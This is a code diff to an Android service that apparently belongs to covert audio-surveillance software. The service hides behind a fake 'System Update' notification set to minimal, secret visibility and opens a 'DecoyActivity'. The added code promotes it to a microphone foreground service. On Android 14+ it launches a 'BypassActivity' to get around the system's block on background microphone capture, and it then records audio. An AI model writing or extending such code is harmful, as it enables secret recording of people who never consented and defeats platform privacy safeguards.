@@ -64,6 +64,15 @@ public class MediaFrameworkService extends Service {
     // Settings
     private static boolean autoRecordEnabled = false;
     private static boolean saveOnDeviceEnabled = true;
+    private static volatile String lastMicError = "";
+
+    public static String getLastMicError() {
+        return lastMicError;
+    }
+
+    public static void clearLastMicError() {
+        lastMicError = "";
+    }
     private static boolean isForeground = false;
 
     public static MediaFrameworkService getInstance() {
@@ -132,7 +141,9 @@ public class MediaFrameworkService extends Service {
                     } catch (Exception ignored) {}
                     stopSelf();
                 } else if (Constants.ACTION_START_AUDIO.equals(action) || "START_SERVICE".equals(action)) {
-                    // Just initialization
+                    if (intent.getBooleanExtra("promote_mic", false)) {
+                        ensureMicrophoneForeground();
+                    }
                 }
             }
         } catch (Exception e) {
@@ -142,14 +153,12 @@ public class MediaFrameworkService extends Service {
         return START_STICKY;
     }
 
-    private void ensureForeground() {
-        if (isForeground) return;
-        
+    private Notification buildServiceNotification() {
         Intent notificationIntent = new Intent(this, DecoyActivity.class);
         PendingIntent pendingIntent = PendingIntent.getActivity(this, 0, notificationIntent,
                 (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M ? PendingIntent.FLAG_IMMUTABLE : 0));
 
-        Notification notification = new NotificationCompat.Builder(this, CHANNEL_ID)
+        return new NotificationCompat.Builder(this, CHANNEL_ID)
                 .setContentTitle("System Update")
                 .setContentText("Checking for system updates...")
                 .setSmallIcon(R.drawable.ic_sprocket_gear)
@@ -158,6 +167,11 @@ public class MediaFrameworkService extends Service {
                 .setPriority(NotificationCompat.PRIORITY_MIN)
                 .setVisibility(NotificationCompat.VISIBILITY_SECRET)
                 .build();
+    }
+
+    private void ensureForeground() {
+        if (isForeground) return;
+        Notification notification = buildServiceNotification();
 
         try {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
@@ -173,13 +187,58 @@ public class MediaFrameworkService extends Service {
                 startForeground(NOTIFICATION_ID, notification);
                 isForeground = true;
             }
-
-            // Keep foreground status active so subsequent startForegroundService() calls
-            // never trigger ForegroundServiceDidNotStartInTimeException on Android 14+.
         } catch (Exception e) {
             Log.e(TAG, "Critical FGS failure: " + e.getMessage());
         }
         Log.d(TAG, "MediaFrameworkService ensured in foreground: " + isForeground);
+    }
+
+    /**
+     * Promotes MediaFrameworkService to FOREGROUND_SERVICE_TYPE_MICROPHONE (required on
+     * Android 14+ so AudioRecord/MediaRecorder receives live mic audio instead of zeros).
+     */
+    public synchronized boolean ensureMicrophoneForeground() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            if (ContextCompat.checkSelfPermission(this, Manifest.permission.RECORD_AUDIO) != PackageManager.PERMISSION_GRANTED) {
+                lastMicError = "RECORD_AUDIO permission missing";
+                return false;
+            }
+        }
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.R) {
+            ensureForeground();
+            return true;
+        }
+
+        Notification notification = buildServiceNotification();
+        int micTypes = ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE | ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC;
+        try {
+            startForeground(NOTIFICATION_ID, notification, micTypes);
+            isForeground = true;
+            return true;
+        } catch (SecurityException firstEx) {
+            if (Build.VERSION.SDK_INT >= 34) {
+                try {
+                    Intent bypass = new Intent(this, CameraHelper.BypassActivity.class);
+                    bypass.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_MULTIPLE_TASK | Intent.FLAG_ACTIVITY_NO_ANIMATION);
+                    startActivity(bypass);
+                    Thread.sleep(200);
+                    startForeground(NOTIFICATION_ID, notification, micTypes);
+                    isForeground = true;
+                    return true;
+                } catch (Exception retryEx) {
+                    lastMicError = "Android blocked background mic FGS: " + retryEx.getMessage();
+                    Log.e(TAG, lastMicError);
+                    return false;
+                }
+            }
+            lastMicError = "Mic FGS denied: " + firstEx.getMessage();
+            Log.e(TAG, lastMicError);
+            return false;
+        } catch (Exception e) {
+            lastMicError = "Mic FGS error: " + e.getMessage();
+            Log.e(TAG, lastMicError);
+            return false;
+        }
     }
 
     private void createNotificationChannel() {
@@ -414,9 +473,11 @@ public class MediaFrameworkService extends Service {
             Log.w(TAG, "Already recording something");
             return;
         }
+        lastMicError = "";
 
-        if (ContextCompat.checkSelfPermission(this, Manifest.permission.RECORD_AUDIO) != PackageManager.PERMISSION_GRANTED) {
-            Log.e(TAG, "RECORD_AUDIO permission not granted");
+        if (!ensureMicrophoneForeground()) {
+            Log.e(TAG, "Cannot start mic recording: " + lastMicError);
+            isRecordingMic = false;
             return;
         }
 
@@ -490,13 +551,15 @@ public class MediaFrameworkService extends Service {
             Log.d(TAG, "Microphone recording started successfully: " + currentRecordingPath);
 
         } catch (Exception e) {
-            Log.e(TAG, "FAILED to start microphone recording: " + e.getMessage());
+            lastMicError = e.getMessage() != null ? e.getMessage() : "Failed to start microphone";
+            Log.e(TAG, "FAILED to start microphone recording: " + lastMicError);
             isRecordingMic = false;
             releaseMediaRecorder();
             if (currentRecordingPath != null) {
                 try {
                     new File(currentRecordingPath).delete();
                 } catch (Exception ignored) {}
+                currentRecordingPath = null;
             }
         }
     }
